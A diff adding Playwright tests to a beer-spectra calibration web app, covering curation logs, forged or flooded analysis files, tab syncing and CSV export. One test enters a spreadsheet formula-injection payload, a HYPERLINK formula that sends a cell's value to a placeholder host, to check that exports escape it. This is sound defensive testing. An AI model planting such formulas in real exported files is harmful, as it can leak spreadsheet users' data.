@@ -631,7 +631,7 @@ n12 = await curNumbers();
 const curRun = await cur.evaluate(async (text) => {
   const AsyncFunction = (async () => {}).constructor;
   const { cv, evaluation, excludedPredictions } = await new AsyncFunction(text.replace(/\n\(\{ cv, evaluation, excludedPredictions \}\);$/, "\nreturn { cv, evaluation, excludedPredictions };"))();
-  return { rmsecv: cv.rmse, rmsep: evaluation.rmse, oof: Array.from(cv.predictions.values), test: evaluation.rows.map((r) => r.predicted), out: Array.from(excludedPredictions.values), outIds: excludedPredictions.ids };
+  return { rmsecv: cv.rmse, rmsep: evaluation.rmse, oof: Array.from(cv.predictions.values), test: evaluation.rows.map((r) => r.predicted), out: excludedPredictions.map((e) => e.predicted), outIds: excludedPredictions.map((e) => e.id) };
 }, curCode);
 const curWorst = worstOf([[curRun.rmsecv, n12.rmsecv], [curRun.rmsep, n12.rmsep], ...curRun.oof.map((v, i) => [v, n12.outOfFold[i]]), ...curRun.test.map((v, i) => [v, n12.testPredictions[i]]), ...curRun.out.map((v, i) => [v, n12.excludedPredictions[i]])]);
 check(
@@ -641,7 +641,7 @@ check(
 );
 // The same script in the script cell (a worker).
 await cur.locator("#script-insert").tap();
-await cur.fill("#script", (await cur.inputValue("#script")) + "\nprint(JSON.stringify({ oof: Array.from(cv.predictions.values), out: Array.from(excludedPredictions.values) }));");
+await cur.fill("#script", (await cur.inputValue("#script")) + "\nprint(JSON.stringify({ oof: Array.from(cv.predictions.values), out: excludedPredictions.map((e) => e.predicted) }));");
 await cur.locator("#script-run").tap();
 await cur.waitForFunction(() => /^(Done|Stopped)/.test(document.getElementById("script-status").textContent), null, { timeout: 30000 });
 const cellOut = JSON.parse((await cur.locator("#script-output pre").allTextContents()).slice(-1)[0]);
@@ -827,7 +827,7 @@ await cur.waitForFunction(() => /^Opened beer-analysis-v1/.test(document.getElem
 check(
   "open: a version-1 file of the live version opens, all 60 predictions match, and it replaces the exclusions on screen",
   [
-    /^Opened beer-analysis-v1\.json: all 60 saved predictions match, largest difference .*The exclusions on screen before \(C12\) were replaced by the file's/.test(await cur.textContent("#file-status")),
+    /^Opened beer-analysis-v1\.json: all 60 saved predictions match, largest difference .*Opening it changed the curation, as logged: restored C12, restored 13\d\d–15\d\d nm\./.test(await cur.textContent("#file-status")),
     (await curNumbers()).excludedIds,
     await cur.evaluate(() => { const s = globalThis.patworksPage.state(); return [s.preprocess, s.from, s.to, s.lv, s.excludedRanges.length]; }),
     await cur.inputValue("#script"),
@@ -896,6 +896,311 @@ await bc.reload();
 await bc.waitForFunction(() => document.getElementById("tile-rmsecv").textContent !== "–");
 check("blind: after a reload the log still holds both curation entries", (await blindLog()).filter((t) => /after test results were seen/.test(t)).length, 2);
 await blindCurContext.close();
+
+// ------------------------------------------------------------------
+// Review findings on curation (each of these failed on 4080e9d).
+const reviewContext = await browser.newContext({ ...devices["iPad (gen 7) landscape"] });
+const rv = await reviewContext.newPage();
+rv.on("console", (message) => message.type() === "error" && errors.push(`review: ${message.text()}`));
+rv.on("pageerror", (error) => errors.push(`review: ${error.message}`));
+rv.on("request", (request) => request.url().startsWith(origin) || foreign.push(request.url()));
+const ready = async (target, url) => {
+  await target.goto(url);
+  await target.waitForFunction(() => globalThis.patworksPage && document.getElementById("tile-rmsecv").textContent !== "–");
+  await idle(target);
+};
+const tapIn = async (target, chart, set, index) => {
+  await target.locator(`#chart-${chart}`).scrollIntoViewIfNeeded();
+  const point = await target.evaluate(([c, s, i]) => globalThis.patworksPage.point(c, s, i), [chart, set, index]);
+  await target.touchscreen.tap(point.x, point.y);
+};
+const curationLines = (target) => target.$$eval("#curation-log li", (items) => items.map((item) => item.textContent));
+const blindLines = (target) => target.$$eval("#blind-status li", (items) => items.map((item) => item.textContent));
+const openIn = async (target, name, json) => {
+  await target.evaluate(() => (document.getElementById("file-status").textContent = ""));
+  await target.setInputFiles("#analysis-open", { name, mimeType: "application/json", buffer: Buffer.from(JSON.stringify(json)) });
+  await target.waitForFunction(() => document.getElementById("file-status").textContent !== "", null, { timeout: 30000 });
+  await idle(target);
+  return target.textContent("#file-status");
+};
+const saveFrom = async (target) => {
+  const [file] = await Promise.all([target.waitForEvent("download"), target.locator("#analysis-save").tap()]);
+  return JSON.parse(await readFile(await file.path(), "utf8"));
+};
+
+// 1, 2, 3: a file never rewrites or displaces this browser's log entries,
+// and the exclusions it changes are logged.
+await ready(rv, `${origin}/?blind=1&lv=4`);
+await rv.locator("#reveal").tap();
+await rv.locator("#curation-form-panel summary").tap();
+await rv.selectOption("#exclude-id", "C7");
+await rv.fill("#exclude-id-reason", "after the test set");
+await rv.locator("#exclude-id-reason").press("Enter");
+check(
+  "review 14: the keyboard route excludes C7 (an id list and a reason, Enter)",
+  [(await rv.evaluate(() => globalThis.patworksPage.numbers())).excludedIds, (await curationLines(rv))[0]?.includes("after the test set")],
+  [["C7"], true],
+);
+const genuine = await saveFrom(rv);
+const genuineCuration = (await curationLines(rv))[0];
+const genuineBlind = (await blindLines(rv)).find((t) => /sample excluded after test results were seen/.test(t));
+const forged = structuredClone(genuine);
+forged.curation.log[0] = { ...forged.curation.log[0], testSeen: false, reason: "decided before unblinding" };
+const forgedExposure = forged.blind.exposures.find((e) => /sample excluded after/.test(e.how));
+forgedExposure.model = "SNV, 400–2250 nm, 4 LV; nothing excluded";
+const forgedStatus = await openIn(rv, "forged.json", forged);
+const afterForge = await curationLines(rv);
+const blindAfterForge = await blindLines(rv);
+check(
+  "review 1: a file cannot rewrite a held entry: this browser's C7 entry and blind entry stay; the file's versions are added beside them, marked",
+  [
+    afterForge.includes(genuineCuration),
+    afterForge.some((t) => /decided before unblinding.*from forged\.json; differs from this browser's entry/.test(t)),
+    blindAfterForge.includes(genuineBlind),
+    blindAfterForge.some((t) => /nothing excluded: sample excluded after test results were seen.*from forged\.json; differs/.test(t)),
+    /2 entries of its logs differ from this browser's entries of the same time/.test(forgedStatus),
+    JSON.parse(await rv.evaluate(() => localStorage.getItem("patworks-online:beer:curation"))).log.some((e) => e.id === "C7" && e.testSeen === true && e.reason === "after the test set" && !e.imported),
+  ],
+  [true, true, true, true, true, true],
+);
+const flood = structuredClone(genuine);
+flood.curation.log = Array.from({ length: 1000 }, (_, i) => ({ at: `2999-01-01T00:00:${String(i % 60).padStart(2, "0")}.${String(i).padStart(3, "0")}Z`, action: "restored", id: "C1", reason: "", testSeen: false }));
+flood.blind.exposures = Array.from({ length: 1000 }, (_, i) => ({ at: `2999-01-01T00:00:${String(i % 60).padStart(2, "0")}.${String(i).padStart(3, "0")}Z`, how: "locked", model: `m${i}`, key: `k${i}` }));
+const floodStatus = await openIn(rv, "flood.json", flood);
+check(
+  "review 2: 1000 future-dated entries are refused and push nothing out of either log",
+  [(await curationLines(rv)).includes(genuineCuration), (await blindLines(rv)).includes(genuineBlind), (await curationLines(rv)).some((t) => /2999|12\/31\/98|1\/1\/99/.test(t)), /2000 entries of its logs were not added/.test(floodStatus)],
+  [true, true, false, true],
+);
+const past = structuredClone(genuine);
+past.curation.log = Array.from({ length: 1500 }, (_, i) => ({ at: new Date(Date.UTC(2020, 0, 1) + i * 1000).toISOString(), action: "restored", id: "C1", reason: "", testSeen: false }));
+await openIn(rv, "past.json", past);
+check(
+  "review 2: files add at most 1000 entries in all, and every entry of this browser stays",
+  [(await curationLines(rv)).filter((t) => /from past\.json/.test(t)).length <= 1000, (await curationLines(rv)).includes(genuineCuration)],
+  [true, true],
+);
+const widened = structuredClone(genuine);
+widened.settings.excluded = [...widened.settings.excluded, { id: "C20", reason: "colleague's" }];
+widened.curation.log = [];
+delete widened.results.excludedIds;
+delete widened.results.excludedPredictions;
+const widenedStatus = await openIn(rv, "widened.json", widened);
+check(
+  "review 3: a file that excludes C20 logs it, by opening, with testSeen, and in the blind-mode log",
+  [
+    (await rv.evaluate(() => globalThis.patworksPage.numbers())).excludedIds,
+    (await curationLines(rv)).some((t) => /^C20 excluded \(“colleague's”\) by opening widened\.json, .*; test results had been seen$/.test(t)),
+    (await blindLines(rv)).some((t) => /excluded C20 \(“colleague's”\) by opening widened\.json: sample excluded after test results were seen/.test(t)),
+    /Opening it changed the curation, as logged: excluded C20\./.test(widenedStatus),
+  ],
+  [["C7", "C20"], true, true, true],
+);
+await rv.setInputFiles("#analysis-open", join(root, "tools/fixtures/page/beer-analysis-v1.json"));
+await rv.waitForFunction(() => /^Opened beer-analysis-v1/.test(document.getElementById("file-status").textContent));
+await idle(rv);
+check(
+  "review 3: a version-1 file that restores everything logs each restore, and in the blind-mode log",
+  [
+    (await rv.evaluate(() => globalThis.patworksPage.numbers())).excludedIds,
+    (await curationLines(rv)).filter((t) => /^C(7|20) restored by opening beer-analysis-v1\.json/.test(t)).length,
+    (await blindLines(rv)).filter((t) => /restored C(7|20) by opening beer-analysis-v1\.json: sample restored after test results were seen/.test(t)).length,
+  ],
+  [[], 2, 2],
+);
+// 10: ranges outside the spectra are ignored and named.
+const offAxis = { ...JSON.parse(readFileSync(join(root, "tools/fixtures/page/beer-analysis-v1.json"), "utf8")), version: 2 };
+offAxis.settings = { ...offAxis.settings, excludedRanges: [[3000, 4000]] };
+const offAxisStatus = await openIn(rv, "outside-axis.json", offAxis);
+check(
+  "review 10: excluded ranges outside the spectra are ignored and named, never 'Variables excluded: .'",
+  [/Variables excluded: \./.test(offAxisStatus), /Ignored as invalid: excludedRanges \(3000–4000: outside the spectra\)/.test(offAxisStatus), (await rv.evaluate(() => globalThis.patworksPage.state())).excludedRanges],
+  [false, true, []],
+);
+await reviewContext.close();
+
+// 4 and 8: two tabs of one browser.
+const tabsContext = await browser.newContext({ ...devices["iPad (gen 7) landscape"] });
+const tabA = await tabsContext.newPage();
+const tabB = await tabsContext.newPage();
+for (const tab of [tabA, tabB]) tab.on("pageerror", (error) => errors.push(`tabs: ${error.message}`));
+await ready(tabA, `${origin}/?blind=1&lv=4`);
+await ready(tabB, `${origin}/?lv=4`);
+check("review 4: tab B starts blind from storage", await tabB.textContent("#tile-rmsep"), "hidden");
+await tabA.locator("#reveal").tap();
+await tapIn(tabB, "predicted", "cal", 6);
+await tabB.locator("#exclude-sample").tap();
+const storedTabs = await tabB.evaluate(() => ({ curation: JSON.parse(localStorage.getItem("patworks-online:beer:curation")), exposures: JSON.parse(localStorage.getItem("patworks-online:beer:exposures")) }));
+check(
+  "review 4: an exclusion in tab B after tab A unblinded counts as after seeing the test set, in both logs",
+  [storedTabs.curation.log.find((e) => e.id === "C7")?.testSeen, storedTabs.exposures.exposures.map((e) => e.how).filter((how) => how !== "seen after locking")],
+  [true, ["locked", "sample excluded after test results were seen"]],
+);
+await tabA.locator("#curation-form-panel summary").tap();
+await tabA.selectOption("#exclude-id", "C12");
+await tabA.locator("#exclude-id-button").tap();
+await tabB.waitForFunction(() => /another tab/.test(document.getElementById("curation-status").textContent), null, { timeout: 10000 }).catch(() => {});
+await idle(tabB);
+check(
+  "review 8: tab B follows tab A's exclusion of C12 at once, and says so",
+  [(await tabB.evaluate(() => globalThis.patworksPage.numbers())).excludedIds, /changed in another tab/.test(await tabB.textContent("#curation-status"))],
+  [["C7", "C12"], true],
+);
+await tabA.reload();
+await tabA.waitForFunction(() => globalThis.patworksPage && document.getElementById("tile-rmsecv").textContent !== "–");
+await idle(tabA);
+check("review 8: a reload of tab A keeps both tabs' exclusions (a replay of the log)", (await tabA.evaluate(() => globalThis.patworksPage.numbers())).excludedIds, ["C7", "C12"]);
+await tabsContext.close();
+
+// 5, 6, 11: a flat excluded spectrum, ids and reasons that look like formulas.
+const flatContext = await browser.newContext({ ...devices["iPad (gen 7) landscape"] });
+const fl = await flatContext.newPage();
+fl.on("pageerror", (error) => errors.push(`flat: ${error.message}`));
+await ready(fl, `${origin}/?lv=4&pre=none`);
+const [beerExample] = await Promise.all([fl.waitForEvent("download"), fl.locator("#script-example").tap()]);
+const flatRows = (await readFile(await beerExample.path(), "utf8")).trim().split("\n").map((line) => line.split(","));
+flatRows[3] = [flatRows[3][0], flatRows[3][1], flatRows[3][2], ...flatRows[3].slice(3).map(() => "0.5")]; // C3 flat
+flatRows[5][0] = "+SUM(1,2)".replace(",", ";"); // C5 renamed: a formula-like id
+const flatCsv = flatRows.map((cells) => cells.join(",")).join("\n");
+await fl.setInputFiles("#spectra-open", { name: "flat.csv", mimeType: "text/csv", buffer: Buffer.from(flatCsv) });
+await fl.waitForFunction(() => /^Opened flat\.csv/.test(document.getElementById("file-status").textContent), null, { timeout: 30000 });
+await idle(fl);
+await fl.locator("#curation-form-panel summary").tap();
+await fl.selectOption("#exclude-id", "C3");
+await fl.fill("#exclude-id-reason", "flat spectrum");
+await fl.locator("#exclude-id-button").tap();
+await fl.selectOption("#exclude-id", "+SUM(1;2)");
+await fl.fill("#exclude-id-reason", '=HYPERLINK("http://example.invalid/?d="&A2,"Details")');
+await fl.locator("#exclude-id-button").tap();
+await fl.locator('label[for="preprocess-snv"]').tap();
+const flatNumbers = await fl.evaluate(() => globalThis.patworksPage.numbers());
+check("review 5: with SNV the flat excluded C3 has no prediction, the other excluded one has", [flatNumbers.excludedIds, Number.isNaN(flatNumbers.excludedPredictions[0]), Number.isFinite(flatNumbers.excludedPredictions[1])], [["C3", "+SUM(1;2)"], true, true]);
+await fl.locator("#code-panel summary").tap();
+await fl.locator("#code-run").tap();
+await fl.waitForFunction(() => /results|failed/.test(document.getElementById("code-status").textContent));
+check("review 5: Run it here agrees (C3 without a prediction on both sides)", /^Same results: \d+ cross-validation, 2 excluded/.test(await fl.textContent("#code-status")) ? true : await fl.textContent("#code-status"), true);
+await fl.locator("#script-insert").tap();
+await fl.fill("#script", (await fl.inputValue("#script")) + "\nprint(JSON.stringify(excludedPredictions.map((e) => [e.id, e.predicted, e.error ?? null])));");
+await fl.locator("#script-run").tap();
+await fl.waitForFunction(() => /^(Done|Stopped)/.test(document.getElementById("script-status").textContent), null, { timeout: 30000 });
+const flatOut = JSON.parse((await fl.locator("#script-output pre").allTextContents()).slice(-1)[0]);
+check(
+  "review 5: the generated script runs and predicts the excluded samples one at a time, C3 with its error",
+  [/^Done/.test(await fl.textContent("#script-status")), flatOut[0][0], flatOut[0][1], /^FLAT_SPECTRUM/.test(flatOut[0][2]), Math.abs(flatOut[1][1] - flatNumbers.excludedPredictions[1]) <= 1e-12],
+  [true, "C3", null, true, true],
+);
+const flatSaved = await saveFrom(fl);
+check("review 5: the saved file holds null for C3", flatSaved.results.excludedPredictions[0], null);
+const flatReopen = await openIn(fl, "flat-analysis.json", flatSaved);
+check("review 5: …and it verifies on reopen", /: all \d+ saved predictions match/.test(flatReopen) ? true : flatReopen, true);
+await fl.locator("#export-panel summary").tap();
+const flatExport = async (kind) => {
+  const [file] = await Promise.all([fl.waitForEvent("download"), fl.locator(`button[data-export="${kind}"]`).tap()]);
+  return readFile(await file.path(), "utf8");
+};
+const flatPredictions = parseCsv(await flatExport("predictions"));
+const flatOutliers = parseCsv(await flatExport("outliers"));
+const c3row = flatPredictions.records.find((r) => r.id === "C3");
+const sumRow = flatPredictions.records.find((r) => r.id === "'+SUM(1;2)");
+check(
+  "review 11: a sample without T²/Q has empty flags, and says 'not predicted'",
+  [c3row.prediction, c3row.t2, c3row.t2_beyond, c3row.q_beyond, flatOutliers.records.find((r) => r.id === "C3").beyond_limit],
+  ["not predicted", "", "", "", ""],
+);
+check(
+  "review 6: text cells that a spreadsheet would read as formulas start with an apostrophe; numbers stay numbers",
+  [
+    Boolean(sumRow), sumRow?.exclusion_reason, flatOutliers.records.some((r) => r.id === "'+SUM(1;2)"),
+    flatPredictions.records.some((r) => Number(r.residual_pct_plato) < 0 && /^-\d/.test(r.residual_pct_plato)),
+    flatPredictions.records.every((r) => !/^[=+@-]/.test(r.id) && !/^[=+@-]/.test(r.exclusion_reason)),
+  ],
+  [true, `'=HYPERLINK("http://example.invalid/?d="&A2,"Details")`, true, true, true],
+);
+await flatContext.close();
+
+// 7, 13, 15, 16, 9: the panel's size and the keyboard.
+for (const [label, options] of [["iPad portrait", { viewport: { width: 1024, height: 1366 }, deviceScaleFactor: 1, hasTouch: true }], ["phone", { ...devices["iPhone 13"] }]]) {
+  const sizeContext = await browser.newContext(options);
+  const sz = await sizeContext.newPage();
+  sz.on("pageerror", (error) => errors.push(`size: ${error.message}`));
+  await sz.goto(`${origin}/?lv=4`);
+  await sz.waitForFunction(() => globalThis.patworksPage && document.getElementById("tile-rmsecv").textContent !== "–");
+  // 30 exclusions, one with an unbroken 200-character reason, and two ranges.
+  await sz.evaluate(() => {
+    const at = (k) => new Date(Date.UTC(2026, 0, 1, 0, 0, k)).toISOString();
+    const log = Array.from({ length: 30 }, (_, k) => ({ at: at(k), action: "excluded", id: `C${k + 1}`, reason: k === 3 ? "x".repeat(200) : `reason ${k}`, testSeen: false }));
+    log.push({ at: at(40), action: "variables excluded", range: [1380, 1520], reason: "", testSeen: false }, { at: at(41), action: "variables excluded", range: [1900, 1950], reason: "", testSeen: false });
+    localStorage.setItem("patworks-online:beer:curation", JSON.stringify({ log }));
+  });
+  await sz.reload();
+  await sz.waitForFunction(() => globalThis.patworksPage && document.getElementById("tile-rmsecv").textContent !== "–");
+  await idle(sz);
+  await sz.locator("#curation-log-panel summary").click();
+  const box = await sz.evaluate(() => ({
+    panel: document.getElementById("curation").getBoundingClientRect().height,
+    excluded: globalThis.patworksPage.numbers().excludedIds.length,
+    wide: document.documentElement.scrollWidth - window.innerWidth,
+    restoreBesideId: [...document.querySelectorAll("#curation-list li")].slice(0, 5).every((li) => {
+      const [id, , restore] = li.children;
+      return Math.abs(id.getBoundingClientRect().top - restore.getBoundingClientRect().top) < 8;
+    }),
+    title: document.getElementById("curation-title").textContent,
+  }));
+  check(
+    `review 7, 15, 16 (${label}): 30 exclusions keep the panel under 600 px (phone 800), Restore beside its id, no sideways scrolling with a 200-character reason, a visible 'Curation' heading`,
+    [box.excluded, box.panel < (label === "phone" ? 800 : 600) ? true : box.panel, box.restoreBesideId, box.wide <= 0 ? true : box.wide, box.title],
+    [30, true, true, true, "Curation"],
+  );
+  await sizeContext.close();
+}
+const keyContext = await browser.newContext({ viewport: { width: 1366, height: 1024 } });
+const kb = await keyContext.newPage();
+kb.on("pageerror", (error) => errors.push(`keyboard: ${error.message}`));
+await ready(kb, `${origin}/?lv=4`);
+const active = () => kb.evaluate(() => document.activeElement?.id || document.activeElement?.getAttribute("aria-label") || document.activeElement?.tagName);
+await kb.locator("#chart-predicted").scrollIntoViewIfNeeded();
+const c12at = await kb.evaluate(() => globalThis.patworksPage.point("predicted", "cal", 11));
+await kb.mouse.click(c12at.x, c12at.y);
+await idle(kb);
+await kb.focus("#exclude-reason");
+await kb.keyboard.type("drift");
+await kb.keyboard.press("Enter");
+await idle(kb);
+const afterExclude = await active();
+await kb.focus("#restore-sample");
+await kb.keyboard.press("Enter");
+await idle(kb);
+const afterRestore = await active();
+await kb.focus("#exclude-reason");
+await kb.keyboard.press("Enter");
+await idle(kb);
+await kb.locator('#curation-list button[aria-label="Restore C12 to the calibration"]').focus();
+await kb.keyboard.press("Enter");
+await idle(kb);
+const afterListRestore = await active();
+check("review 13: focus moves to the counterpart control after Exclude and Restore, never to <body>", [afterExclude, afterRestore, afterListRestore !== "BODY"], ["restore-sample", "exclude-reason", true]);
+// 9 and 14: ranges typed in; a range that changes nothing is refused and not logged.
+await kb.locator("#curation-form-panel summary").click();
+const typeRange = async (from, to) => {
+  await kb.fill("#range-from", String(from));
+  await kb.fill("#range-to", String(to));
+  await kb.press("#range-to", "Enter");
+  await idle(kb);
+  return [(await kb.evaluate(() => globalThis.patworksPage.state())).excludedRanges.length, await kb.locator("#curation-log li").count(), await kb.textContent("#curation-status")];
+};
+const logBefore = await kb.locator("#curation-log li").count();
+const typed = await typeRange(1380, 1520);
+const inside = await typeRange(1400, 1450);
+await kb.click('button.preset[data-from="1100"]');
+const outside = await typeRange(1500, 1600);
+check(
+  "review 9, 14: a typed range is excluded; one inside it, or outside the window, is refused, not logged and not refitted",
+  [typed.slice(0, 2), inside.slice(0, 2), /already excluded; nothing changed/.test(inside[2]), outside.slice(0, 2), /lies outside the window; nothing was excluded/.test(outside[2])],
+  [[1, logBefore + 1], [1, logBefore + 1], true, [1, logBefore + 1], true],
+);
+await keyContext.close();
+check("review 12: the hint under Download every prediction names the new columns", /T² and Q with their limits/.test(readFileSync(join(web, "index.html"), "utf8").match(/id="csv-hint">([^<]*)</)[1]), true);
+check("review 17: style.css has each export rule once", readFileSync(join(web, "style.css"), "utf8").match(/^\.export-list li /gm).length, 1);
 
 // Locking while a newer fit is pending logs the model whose results were on
 // screen at the lock, then the new one when it arrives.
